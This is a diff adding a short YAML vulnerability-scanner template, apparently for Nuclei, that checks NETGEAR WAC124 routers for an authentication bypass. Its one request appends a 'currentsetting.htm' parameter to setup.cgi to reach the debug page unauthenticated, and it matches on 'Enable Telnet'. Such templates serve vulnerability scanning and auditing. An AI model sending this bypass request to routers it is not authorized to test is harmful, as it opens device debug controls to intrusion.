@@ -1,0 +1,24 @@
+id: netgear-wac124-router-auth-bypass
+info:
+  name: NETGEAR WAC124 - Authentication Bypass
+  severity: high
+  tags:
+  - netgear
+  - auth-bypass
+  - router
+  - iot
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/setup.cgi?next_file=debug.htm&x=currentsetting.htm'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - Enable Telnet
